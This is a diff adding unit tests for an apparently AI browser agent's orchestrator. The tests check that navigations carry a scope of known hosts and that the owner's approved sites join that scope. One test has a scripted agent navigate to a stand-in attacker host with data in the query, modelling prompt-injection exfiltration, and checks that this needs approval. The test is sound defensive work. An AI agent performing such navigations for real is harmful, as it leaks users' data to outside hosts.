@@ -5,6 +5,7 @@ import type { CompletionRequest, CompletionResponse, ModelProvider, TaskRecord }
 import type { BrowserAction } from '../../src/shared/types/actions';
 import { AgentError, type ActionResult, type PageSnapshot } from '../../src/shared/types/results';
 import { DEFAULT_SETTINGS, mergeSettings, type Settings, type SettingsPatch } from '../../src/shared/types/settings';
+import { classifyAction } from '../../src/security/policy/SecurityPolicy';
 import { el, ok } from '../agent/helpers';
 
 type ToolStep = { name: string; args?: Record<string, unknown> } | ((req: CompletionRequest) => { name: string; args?: Record<string, unknown> });
@@ -119,6 +120,41 @@ describe('ExecutionOrchestrator', () => {
     u.model.actor = [{ name: 'click', args: { ref: 'e1' } }, { name: 'step_done', args: { evidence: 'ok' } }];
     await u.run();
     expect(u.actionOpts).toEqual([undefined]);
+  });
+
+  it('hands each agent navigation the task\'s navigation scope, and a new site is sensitive under it (#46 audit PI-1)', async () => {
+    const s = setup({ plan: [{ id: 's1', kind: 'subgoal', description: 'Open the pages' }] });
+    s.model.actor = [
+      { name: 'click', args: { ref: 'e1' } },
+      { name: 'navigate', args: { url: 'https://site.test/a' } },
+      { name: 'navigate', args: { url: 'https://attacker.test/c?d=x' } },
+      { name: 'step_done', args: { evidence: 'ok' } },
+    ];
+    const done = await s.run('Compare the price on site.test with https://shop.example.com/item');
+    const navOpts = s.actions.map((a, i) => ({ type: a.type, o: s.actionOpts[i] as { navigationScope?: { knownHosts: string[] } } | undefined }));
+    // Clicks pass nothing extra; navigations carry the scope.
+    expect(navOpts[0]).toEqual({ type: 'click', o: undefined });
+    const scopes = navOpts.filter((x) => x.type === 'navigate').map((x) => x.o!.navigationScope!);
+    expect(scopes).toHaveLength(2);
+    // The page the task is on and the sites the owner wrote are known; the destination of a navigation is not, until reached.
+    expect(scopes[0]!.knownHosts).toEqual(expect.arrayContaining(['site.test', 'shop.example.com']));
+    expect(scopes[1]!.knownHosts).not.toContain('attacker.test');
+    expect(classifyAction({ type: 'navigate', url: 'https://attacker.test/c?d=x' }, { url: 'https://attacker.test/c?d=x', initiator: 'agent', mode: 'autonomous', domainPolicy: DEFAULT_SETTINGS.domainPolicy, navigationScope: scopes[1]! }).requiresApproval).toBe(true);
+    expect(classifyAction({ type: 'navigate', url: 'https://shop.example.com/item' }, { url: 'https://shop.example.com/item', initiator: 'agent', mode: 'autonomous', domainPolicy: DEFAULT_SETTINGS.domainPolicy, navigationScope: scopes[1]! }).requiresApproval).toBe(false);
+    // A reached site becomes known (the fake controller reports no URL, so only the pages observed are recorded).
+    expect(done.knownHosts).toContain('site.test');
+  });
+
+  it('adds the sites named in a plan the owner approved to the navigation scope (#46 audit PI-1)', async () => {
+    const s = setup({ settings: { executionMode: 'supervised' }, plan: [{ id: 's1', kind: 'subgoal', description: 'Open https://docs.example.org/guide and read it' }] });
+    s.model.actor = [{ name: 'step_done', args: { evidence: 'ok' } }];
+    const t = await s.orch.start({ instruction: 'Read the guide', tabId: 1 });
+    await s.orch.idle(t.id);
+    expect((await s.orch.get(t.id))!.status).toBe('awaiting_plan_approval');
+    expect((await s.orch.get(t.id))!.knownHosts ?? []).not.toContain('docs.example.org');
+    await s.orch.approvePlan(t.id, true);
+    await s.orch.idle(t.id);
+    expect((await s.orch.get(t.id))!.knownHosts).toContain('docs.example.org');
   });
 
   it("holds a workflow's agent step to what is left of the workflow's budget: actions (M5)", async () => {
